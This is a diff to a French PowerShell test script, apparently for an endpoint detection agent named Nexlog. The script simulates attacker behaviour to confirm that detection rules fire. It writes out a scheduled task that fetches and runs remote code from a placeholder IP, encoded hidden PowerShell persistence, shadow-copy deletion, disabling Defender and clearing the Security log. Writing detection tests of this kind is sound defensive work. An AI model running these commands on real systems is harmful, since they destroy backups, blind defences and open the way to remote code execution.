@@ -71,7 +71,7 @@ $m = (Api GET '/api/machines').machines
 Noter ($m | ConvertTo-Json -Depth 6)
 Verifier "machine visible dans Nexlog" (@($m).Count -ge 1)
 Noter ("ProductType {0}, InstallationType {1}" -f (Get-ItemProperty HKLM:\SYSTEM\CurrentControlSet\Control\ProductOptions).ProductType, (Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion').InstallationType)
-Verifier "reconnue comme serveur" ($m[0].role -eq 'serveur')
+Verifier "reconnue comme serveur ($(@($m)[0].role))" (@($m)[0].role -eq 'serveur')
 
 # --- Actions suspectes -----------------------------------------------------------
 $ErrorActionPreference = 'Continue' # ces commandes échouent exprès
@@ -84,15 +84,15 @@ Add-LocalGroupMember -SID S-1-5-32-544 -Member support2
 Noter 'Programme caché au démarrage de la session'
 Set-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' MajService 'powershell.exe -w hidden -nop -enc SQBFAFgA'
 Noter 'Tâche planifiée'
-schtasks.exe /create /tn MajEssai /sc onlogon /tr 'powershell.exe -w hidden -nop -c "iex(New-Object Net.WebClient).DownloadString(''http://192.0.2.7/a'')"' /f | Out-Null
+Register-ScheduledTask MajEssai -Trigger (New-ScheduledTaskTrigger -AtLogOn) -Action (New-ScheduledTaskAction -Execute powershell.exe -Argument "-w hidden -nop -c ""iex(New-Object Net.WebClient).DownloadString('http://192.0.2.7/a')""") -Force | Out-Null
 Noter 'Nouveau service'
 sc.exe create EssaiSvc binPath= 'cmd.exe /c powershell -enc SQBFAFgA' | Out-Null
 Noter 'Sauvegardes'
 vssadmin.exe delete shadows /all /quiet 2>&1 | Out-Null
 Noter 'Commande cachée'
-powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand 'JABhAD0AMQA=' | Out-Null
+powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand ([Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes('$a = 1; Write-Output "essai sans danger"'))) | Out-Null
 Noter 'Antivirus'
-try { Set-MpPreference -DisableRealtimeMonitoring $true } catch { Noter "Defender : $($_.Exception.Message)" }
+try { Set-MpPreference -DisableRealtimeMonitoring $false; Start-Sleep 8; Set-MpPreference -DisableRealtimeMonitoring $true } catch { Noter "Defender : $($_.Exception.Message)" }
 Start-Sleep 45
 Noter 'Effacement du journal'
 wevtutil.exe cl Security
@@ -107,7 +107,8 @@ foreach ($x in $a.alertes) { (Api GET "/api/alertes/$($x.id)" | ConvertTo-Json -
 (Api GET '/api/synthese' | ConvertTo-Json -Depth 8) | Set-Content "$Resultats\synthese.json" -Encoding UTF8
 $signaux = Get-ChildItem $Resultats -Filter 'alerte-*.json' | ForEach-Object { (Get-Content $_.FullName -Raw -Encoding UTF8 | ConvertFrom-Json).signaux } | ForEach-Object { $_.regle } | Sort-Object -Unique
 Noter "Règles déclenchées : $($signaux -join ' ')"
-Verifier "alerte rouge" (@($a.alertes | Where-Object { $_.niveau -eq 'rouge' }).Count -ge 1)
+foreach ($r in 'NX-CON-01', 'NX-CPT-02', 'NX-PRG-01', 'NX-PRG-03', 'NX-PRG-05', 'NX-PRG-08', 'NX-PRO-01', 'NX-PRO-10') { Verifier "règle $r" ($signaux -contains $r) }
+Verifier "alerte rouge" (@($a.alertes | Where-Object { $_.niveau -eq 2 }).Count -ge 1)
 
 $p = Get-Process nexlog-agent | Where-Object { $_.SessionId -eq 0 } | Select-Object -First 1
 Noter ("Agent : {0:N1} Mo en mémoire ({1:N1} Mo privés), {2:N2} s de processeur en {3:N0} s" -f ($p.WorkingSet64 / 1MB), ($p.PrivateMemorySize64 / 1MB), $p.TotalProcessorTime.TotalSeconds, ((Get-Date) - $p.StartTime).TotalSeconds)
@@ -129,7 +130,7 @@ Verifier "service retiré" (-not (Get-Service NexlogAgent -ErrorAction SilentlyC
 Verifier "dossiers retirés" (-not (Test-Path 'C:\Program Files\Nexlog') -and -not (Test-Path 'C:\ProgramData\Nexlog'))
 Verifier "politique d'audit d'origine remise" ((& auditpol.exe /get /category:* /r | Out-String) -eq $avantAudit)
 Stop-Process $s
-foreach ($f in Get-ChildItem $Resultats -Filter '*.json') { Write-Host "::group::$($f.Name)"; Get-Content $f.FullName -Raw -Encoding UTF8 | Write-Host; Write-Host '::endgroup::' }
+foreach ($f in Get-ChildItem $Resultats -Filter '*.json' | Where-Object { $_.Name -ne 'synthese.json' }) { Write-Host "::group::$($f.Name)"; Get-Content $f.FullName -Raw -Encoding UTF8 | Write-Host; Write-Host '::endgroup::' }
 foreach ($f in 'agent.log', 'serveur.txt', 'serveur-erreurs.txt') { Write-Host "::group::$f"; Get-Content "$Resultats\$f" -Encoding UTF8 -ErrorAction SilentlyContinue | Write-Host; Write-Host '::endgroup::' }
 if ($echecs) { Noter "ÉCHECS : $($echecs -join ' | ')"; exit 1 }
 Noter 'Tout est bon.'
